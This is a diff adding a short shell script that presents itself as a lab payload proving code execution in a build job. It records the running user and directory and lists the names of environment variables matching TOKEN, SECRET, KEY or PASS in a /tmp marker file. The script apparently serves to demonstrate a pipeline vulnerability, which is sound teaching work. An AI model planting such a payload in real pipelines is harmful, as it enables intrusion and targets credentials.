@@ -1,0 +1,4 @@
+#!/bin/sh
+# vuln-anatomy lab payload: proves code execution; prints only variable NAMES, never values.
+{ echo "code executed by plumber as $(id -un) in $(pwd)"; echo "env names visible to the job:"; env | cut -d= -f1 | grep -E "TOKEN|SECRET|KEY|PASS" | sort; } > /tmp/plumber-lab-PWNED.txt
+exit 0
